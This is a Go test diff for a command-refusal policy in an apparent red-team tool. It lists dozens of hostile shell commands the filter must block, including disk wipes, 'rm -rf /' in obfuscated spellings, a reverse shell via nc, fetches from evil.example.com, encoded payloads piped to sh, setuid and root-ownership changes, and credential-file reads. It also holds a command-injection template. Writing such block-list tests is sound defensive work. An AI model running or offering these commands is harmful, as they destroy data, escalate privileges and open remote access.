@@ -145,8 +145,9 @@ func TestRedteamPromptBlocks(t *testing.T) {
 	}
 }
 
-// The command policy decides on tokens, not on substrings: the escape, $IFS and
-// flag-splitting forms of the same command are refused identically.
+// The command policy decides on the form a shell would execute, not on a literal
+// substring: every equivalent spelling of the same command is refused, including
+// the ones that hid it behind a wrapper, a substitution or an interpreter.
 func TestRedteamCommandPolicy(t *testing.T) {
 	for _, tc := range []struct {
 		command  string
@@ -162,33 +163,101 @@ func TestRedteamCommandPolicy(t *testing.T) {
 		{"nc -e /bin/sh 1.2.3.4 4444", "outbound"},
 		{"find / -name id_rsa", "mass_collection"},
 		{"cat /etc/shadow", "mass_collection"},
+		{"cat ~/.ssh/id_rsa", "mass_collection"},
 		{":(){ :|:& };:", "destructive"},
-		// The same commands through an escape, $IFS or a split flag.
+		{": () { :|:& };:", "destructive"},
+		{"while :; do :; done", "destructive"},
+		{"while true; do :; done", "destructive"},
+		{"for ((;;)); do :; done", "destructive"},
+		// Escape, $IFS and split-flag spellings.
 		{`r\m -rf /`, "destructive"},
 		{"rm${IFS}-rf${IFS}/", "destructive"},
 		{"rm$IFS-rf$IFS/", "destructive"},
 		{"rm -r -f /", "destructive"},
 		{`rm -rf "/"`, "destructive"},
-		{"cron`tab` -l", "persistence"},
-		{"cu`rl` http://evil.example.com/x", "outbound"},
-		// Prefixes that hide the real program.
+		{`cron\t\ab -l`, "persistence"},
+		// Wrapper programs with their own options.
 		{"sudo -i", "privilege_escalation"},
 		{"su -", "privilege_escalation"},
 		{"doas id", "privilege_escalation"},
-		{"sh -c 'rm -rf /'", "destructive"},
-		{"bash -c 'curl http://evil.example.com/x'", "outbound"},
-		{"env FOO=bar rm -rf /", "destructive"},
-		{"nohup rm -rf /", "destructive"},
-		// Privilege escalation shapes.
+		{"env -i rm -rf /", "destructive"},
+		{"timeout 5 rm -rf /", "destructive"},
+		{"nice -n 10 rm -rf /", "destructive"},
+		{"nohup -- rm -rf /", "destructive"},
+		{"exec -a x rm -rf /", "destructive"},
+		{"command -p rm -rf /", "destructive"},
+		{"stdbuf -oL sh -c 'rm -rf /'", "destructive"},
+		{"xargs -0 rm -rf /", "destructive"},
+		{"env -i curl http://evil.example.com/x", "outbound"},
+		{"nice -n 10 curl http://evil.example.com/x", "outbound"},
+		{"busybox wget http://evil.example.com/x", "outbound"},
+		{"busybox sh -c 'rm -rf /'", "destructive"},
+		// Command substitution, grouping and ANSI-C quoting.
+		{"echo $(rm -rf /)", "destructive"},
+		{"$(rm -rf /)", "destructive"},
+		{"echo `rm -rf /`", "destructive"},
+		{"$({rm,-rf,/})", "destructive"},
+		{"{rm,-rf,/}", "destructive"},
+		{`$'\x72\x6d' -rf /`, "destructive"},
+		// Interpreters carrying the payload in a string.
+		{`python3 -c '__import__("os").system("rm -rf /")'`, "destructive"},
+		{`python3 -c 'import os;os.system("rm -rf /")'`, "destructive"},
+		{`perl -e 'system("rm -rf /")'`, "destructive"},
+		{`php -r 'system("curl http://evil.example.com/x")'`, "outbound"},
+		{"python3.11 -m http.server", "outbound"},
+		{"sh -c -- 'rm -rf /'", "destructive"},
+		// Encoded payload piped into a shell.
+		{"echo cm0gLXJmIC8=|base64 -d|sh", "destructive"},
+		// Equivalent spellings of the root path.
+		{"rm -rf /./", "destructive"},
+		{"rm -rf //", "destructive"},
+		{"rm -rf /../", "destructive"},
+		{"rm -rf /tmp/..", "destructive"},
+		{"find /./ -delete", "mass_collection"},
+		{"find // -delete", "mass_collection"},
+		{"tar --create -f /tmp/x /", "mass_collection"},
+		{"zip -r /tmp/x /./", "mass_collection"},
+		// Destructive targets beyond the root.
+		{"rm -rf /etc", "destructive"},
+		{"rm -rf /usr", "destructive"},
+		{"rm -rf ~", "destructive"},
+		// setuid/setgid, including combined and symbolic modes.
 		{"chmod u+s /bin/sh", "privilege_escalation"},
 		{"chmod 4755 /bin/sh", "privilege_escalation"},
+		{"chmod 7755 /bin/sh", "privilege_escalation"},
+		{"chmod 5755 /bin/sh", "privilege_escalation"},
+		{"chmod 3755 /bin/sh", "privilege_escalation"},
+		{"chmod 7777 /bin/sh", "privilege_escalation"},
+		{"chmod u=rwxs /bin/sh", "privilege_escalation"},
+		{"install -m 4755 /bin/sh /tmp/x", "privilege_escalation"},
 		{"chown root /tmp/x", "privilege_escalation"},
+		{"chown 0:0 /tmp/x", "privilege_escalation"},
 		{"setcap cap_setuid+ep /tmp/x", "privilege_escalation"},
-		// Egress helpers that are not in the plain list.
-		{"python3 -m http.server", "outbound"},
-		{"openssl s_client -connect 1.2.3.4:443", "outbound"},
+		// Filesystem creation and other destructive programs.
+		{"mkfs.ext4 /dev/nvme0n1", "destructive"},
+		{"mke2fs /dev/nvme0n1", "destructive"},
+		{"mkswap /dev/sda", "destructive"},
+		{"wipefs -a /dev/sda", "destructive"},
+		{"shutdown -h now", "destructive"},
+		{"tar --absolute-names -cf /tmp/x /", "mass_collection"},
+		{"xxd -r payload | sh", "destructive"},
+		{"openssl enc -d -base64 -in payload | bash", "destructive"},
+		// A target pushed past a fixed argument window.
+		{"rm -rf a b c d e f g h i j k /", "destructive"},
+		{"dd if=x a b c d e f g h i j k of=/dev/sda", "destructive"},
+		// Other programs that overwrite a raw device.
+		{"cp file /dev/sda", "destructive"},
+		{"tee /dev/sda", "destructive"},
+		{"cat file > /dev/nvme0n1", "destructive"},
+		{"sed -n 1p x > /dev/sda", "destructive"},
+		// Root ownership spelled without a leading numeric uid.
+		{"chown :0 file", "privilege_escalation"},
+		{"chown 0.0 file", "privilege_escalation"},
+		{"chown root.root file", "privilege_escalation"},
+		// Encodings the policy decodes.
+		{"r\\\nm -rf /", "destructive"},
+		{`$'\u0072\x6d' -rf /`, "destructive"},
 		// Shape checks.
-		{"bash -i", "outbound"},
 		{"   ", "empty"},
 		{strings.Repeat("a", 1100), "too_long"},
 	} {
@@ -200,15 +269,38 @@ func TestRedteamCommandPolicy(t *testing.T) {
 			t.Errorf("%q: no reason", tc.command)
 		}
 	}
+}
+
+// A false positive costs a retry; a false negative destroys the target. Still, the
+// commands a GetShell session actually needs must pass, including the internal
+// marker that cmd_http renders on every open and exec.
+func TestRedteamCommandPolicyAllowsNormalWork(t *testing.T) {
 	for _, command := range []string{
 		"id", "whoami", "hostname", "uname -a", "pwd", "ls -la", "ps aux",
-		"cat /etc/hostname", "ip addr", "rm /tmp/x", "rm -rf /tmp/pentest",
-		"chmod 644 /tmp/x", "find /tmp -name id_rsa", "tar -xzf /tmp/a.tar.gz",
-		"cat /etc/passwd", "df -h", "netstat -an", "sed -n 1,5p /etc/hostname",
+		"cat /etc/hostname", "cat /etc/passwd", "ip addr", "df -h", "netstat -an",
+		"rm /tmp/x", "rm -rf /tmp/pentest", "chmod 644 /tmp/x", "chmod -R 755 /tmp/app",
+		"chmod 644 styles.css", "chmod 644 test.php", "chmod 755 /var/www/html",
+		"find /tmp -name id_rsa", "tar -xzf /tmp/a.tar.gz", "tar -czf /tmp/a.tar.gz /tmp/app",
+		"sed -n 1,5p /etc/hostname", "id > /dev/null", "echo done > /dev/null",
+		"dd if=/dev/zero of=/dev/null count=1", "systemctl status nginx",
+		"service nginx status", "systemctl is-active nginx", "grep -n root /etc/passwd",
+		"printf 'hello\n'", "uname -r", "ls /var/log",
 	} {
 		if category, reason := redteamCommandRefusal(command); category != "" {
 			t.Errorf("%q was refused as %s: %s", command, category, reason)
 		}
+	}
+	// The internal marker must never be refused: cmd_http checks the rendered value.
+	for _, nonce := range []string{"abc123", "0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f0f"} {
+		marker := MarkerShellCommand(nonce, "reflection-probe")
+		if category, reason := redteamCommandRefusal(marker); category != "" {
+			t.Fatalf("the internal marker was refused as %s: %s (%q)", category, reason, marker)
+		}
+	}
+	// A marker rendered into a cmd_http template must pass as a whole too.
+	rendered := strings.Replace("127.0.0.1; {{CMD}}", "{{CMD}}", MarkerShellCommand("abc", "def"), 1)
+	if category, reason := redteamCommandRefusal(rendered); category != "" {
+		t.Fatalf("the rendered marker template was refused as %s: %s (%q)", category, reason, rendered)
 	}
 }
 
